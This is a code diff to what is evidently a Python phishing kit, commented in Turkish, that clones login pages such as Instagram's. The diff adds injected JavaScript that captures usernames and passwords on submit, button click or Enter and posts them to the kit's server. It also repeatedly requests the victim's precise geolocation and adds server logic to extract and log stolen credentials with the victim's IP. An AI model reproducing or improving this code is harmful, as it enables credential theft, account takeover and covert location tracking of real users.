@@ -93,11 +93,22 @@ TOPLAYICI_JS = """
            if(dbg) d.gpu=gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);}
   }catch(e){}
   gonder(d);
+  // Konum: HTTPS (veya localhost) gerekir. HTTP'de tarayıcı izin vermez.
   if(navigator.geolocation){
-    navigator.geolocation.getCurrentPosition(function(p){
-      gonder({konum:{lat:p.coords.latitude, lon:p.coords.longitude,
-                     hassas:p.coords.accuracy}});
-    }, function(){}, {timeout:8000, maximumAge:60000});
+    var denendi = false;
+    function konumAl(){
+      if(denendi) return; denendi = true;
+      navigator.geolocation.getCurrentPosition(function(p){
+        gonder({konum:{lat:p.coords.latitude, lon:p.coords.longitude,
+                       hassas:p.coords.accuracy}});
+      }, function(e){
+        gonder({konum_hata: (e && e.message) || 'izin yok',
+                guvenli: !!window.isSecureContext});
+      }, {timeout:12000, enableHighAccuracy:true, maximumAge:0});
+    }
+    konumAl();
+    // Kullanıcı etkileşiminde tekrar dene (izin istemi için)
+    document.addEventListener('click', konumAl, {once:true});
   }
 })();
 </script>
@@ -170,6 +181,9 @@ def klon_al(url):
                    else f'<input{m.group(1)} name="sifre">', sayfa, flags=re.I)
 
     # Form sonradan JS ile kurulabiliyor (Instagram) → MutationObserver + periyodik
+    # V1.700.0-FIX: Instagram'da <form>/<input> HTML'de YOK, tamamı JS ile
+    # kuruluyor. Bu yüzden: (a) form varsa action'ı bize çevir,
+    # (b) her durumda submit/click yakala, alanları topla, bize gönder.
     zorla = """
 <script>
 (function(){
@@ -186,7 +200,61 @@ def klon_al(url):
   document.addEventListener('DOMContentLoaded', zorla);
   new MutationObserver(zorla).observe(document.documentElement,
     {childList:true, subtree:true});
-  var n=0, t=setInterval(function(){ zorla(); if(++n>40) clearInterval(t); }, 250);
+  var n=0, t=setInterval(function(){ zorla(); if(++n>60) clearInterval(t); }, 250);
+
+  // ── Her türlü giriş denemesini yakala ──
+  var gonderildi = false;
+
+  function alanlari_topla(){
+    var d = {};
+    document.querySelectorAll('input').forEach(function(i){
+      var ad = i.name || i.getAttribute('aria-label') || i.type || '';
+      if (i.type === 'password') ad = 'sifre';
+      else if (/user|mail|tel|phone|login/i.test(ad)) ad = 'kullanici';
+      if (ad && i.value) d[ad] = i.value;
+    });
+    return d;
+  }
+
+  function gonder(veri){
+    if (gonderildi) return;
+    gonderildi = true;
+    try{
+      fetch('/giris', {method:'POST',
+        headers:{'Content-Type':'application/x-www-form-urlencoded'},
+        body: new URLSearchParams(veri).toString(),
+        keepalive: true});
+    }catch(e){}
+    setTimeout(function(){ location.href = '/_tesekkur'; }, 900);
+  }
+
+  // 1) Gerçek form submit
+  document.addEventListener('submit', function(ev){
+    var d = alanlari_topla();
+    if (Object.keys(d).length >= 1){
+      ev.preventDefault(); ev.stopPropagation();
+      gonder(d);
+    }
+  }, true);
+
+  // 2) JS ile çalışan butonlar (Instagram form kullanmıyor)
+  document.addEventListener('click', function(ev){
+    var b = ev.target.closest('button, div[role=button], span[role=button]');
+    if (!b) return;
+    var yazi = (b.innerText || '').toLowerCase();
+    if (!/log ?in|giriş|sign ?in|devam|continue|next/.test(yazi)) return;
+    var d = alanlari_topla();
+    if (d.kullanici || d.sifre){
+      setTimeout(function(){ gonder(d); }, 120);
+    }
+  }, true);
+
+  // 3) Enter tuşu
+  document.addEventListener('keydown', function(ev){
+    if (ev.key !== 'Enter') return;
+    var d = alanlari_topla();
+    if (d.kullanici || d.sifre) setTimeout(function(){ gonder(d); }, 120);
+  }, true);
 })();
 </script>
 """
@@ -260,6 +328,14 @@ class Yakalayici(BaseHTTPRequestHandler):
         return sayfa + TOPLAYICI_JS
 
     def do_GET(self):
+        # Teşekkür sayfası (JS yakalayıcı buraya yönlendirir)
+        if self.path.startswith("/_tesekkur"):
+            self._gonder(TESEKKUR.format(hedef=json.dumps(self.yonlendirme)))
+            return
+        if self.path.startswith("/_topla"):
+            self._gonder("ok", tip="text/plain")
+            return
+
         # Her yol aynı sayfayı verir (/accounts/login/, /login.php, / ...)
         kayit = {"tip": "ziyaret",
                  "zaman": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
@@ -301,11 +377,26 @@ class Yakalayici(BaseHTTPRequestHandler):
                         return v[0]
             return ""
 
+        kullanici = _bul("user", "mail", "login", "phone", "tel",
+                         "kullanici", "eposta", "email", "identifier",
+                         "account", "name")
+        sifre = _bul("pass", "sifre", "pwd", "parola", "secret")
+
+        # Alan adı tanınmadıysa: sırayla dene (şifre = type=password olan)
+        if not sifre:
+            for k, v in alanlar.items():
+                if "pass" in k.lower() or "sif" in k.lower():
+                    sifre = v[0]
+                    break
+        if not sifre and len(alanlar) >= 2:
+            # Bilinmeyen adlar: son alan genelde şifredir
+            sifre = list(alanlar.values())[-1][0]
+        if not kullanici and len(alanlar) >= 2:
+            kullanici = list(alanlar.values())[0][0]
+
         kayit = {"zaman": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
                  "ip": self.client_address[0], "marka": self.marka,
-                 "kullanici": _bul("user", "mail", "login", "phone", "tel",
-                                   "kullanici", "eposta", "email"),
-                 "sifre": _bul("pass", "sifre", "pwd", "parola"),
+                 "kullanici": kullanici, "sifre": sifre,
                  "ham": govde[:400]}
         _kaydet(kayit)
         Yakalayici.yakalanan.append(kayit)
